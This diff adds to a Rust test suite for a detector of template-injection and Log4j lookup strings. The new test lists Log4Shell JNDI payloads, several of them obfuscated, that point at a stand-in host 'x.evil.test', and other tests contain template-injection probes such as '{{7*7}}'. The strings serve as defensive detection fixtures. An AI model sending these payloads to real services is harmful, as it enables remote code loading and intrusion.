@@ -65,6 +65,15 @@ fn php_and_java_templates() {
 }
 
 #[test]
+fn lookups_of_log4j() {
+    assert_found(&[
+        "${jndi:ldap://x.evil.test/a}", "admin${jndi:dns://x.evil.test}", "${jndi:${lower:l}${lower:d}a${lower:p}://x.evil.test/a}",
+        "${${::-j}${::-n}${::-d}${::-i}:ldap://x.evil.test/a}", "${${env:NONE:-j}ndi:rmi://x.evil.test/a}", "${${lower:J}ndi:ldap://x.evil.test/a}",
+        "${${upper:j}${upper:n}di:ldap://x.evil.test/a}", "${JNDI:LDAP://x.evil.test/a}", "${${sys:x:-j}${date:n:-n}di:ldap://x.evil.test}",
+    ]);
+}
+
+#[test]
 fn a_probe_that_only_computes_is_found() {
     assert_found(&[
         "{{7*7}}", "{{7*'7'}}", "{{(7)*(7)}}", "{{7*7*7}}", "{{7**2}}", "{{'a'*9}}", "{{0x31*1}}", "{{7*7|int}}", "{{-7*7-}}", "{{7+7}}", "*{7*7}", "${{7*7}}",
@@ -77,7 +86,7 @@ fn templates_and_code_that_people_write_are_text() {
     for text in [
         "Hello {{ user.name }}, your order {{order_id}} is ready", "{{ item.price * item.count }}", "{{ 1 + 1 }}", "{{config.title}}", "use {{config}} in the file",
         "{% for x in items %}{{ x|lower }}{% endfor %}", "{% if user.is_admin %}yes{% endif %}", "${data.constructor.name}(${data.length})", "${java.io.tmpdir}/x",
-        "${java.version}", "rg {{[--passthru|--passthrough]}}", "{{66+99|2^4|6 feet to cm|...}}", "#setup\nimport os\nos.system('aplay x.wav')", "# set the name\nx.__init__()",
+        "${java.version}", "${PORT:-8}", "${1:-y}", "${env:HOME}", "${env:LEVEL:-info}", "${lower:NAME}", "the jndi: prefix", "rg {{[--passthru|--passthrough]}}", "{{66+99|2^4|6 feet to cm|...}}", "#setup\nimport os\nos.system('aplay x.wav')", "# set the name\nx.__init__()",
         "<%= link_to 'Home', root_path %>", "<% if (a) { %>b<% } %>", "* { margin: 0 }", "*{color:red}", "${process.env.HOME}", "it''s {{ok}}", "a{{b}}'c'+'d'",
         "{{ 'it''s' }}", "+39 02 {{phone}}", "[#assignment] {{x}}",
     ] {
@@ -87,7 +96,7 @@ fn templates_and_code_that_people_write_are_text() {
 
 #[test]
 fn repeated_openings_take_linear_time() {
-    for unit in ["*{", "#set(", "<#assign ", "{{'a'+'", "{{a''", "*{7*", "{%set x=", "{{7*7*", "${'a'~'b", "{{config"] {
+    for unit in ["*{", "#set(", "<#assign ", "{{'a'+'", "{{a''", "*{7*", "{%set x=", "{{7*7*", "${'a'~'b", "{{config", "${a:", "${lower:j", "${a:b:-c}"] {
         let flood = unit.repeat((1 << 18) / unit.len());
         let started = std::time::Instant::now();
         let _ = is_found(&flood);
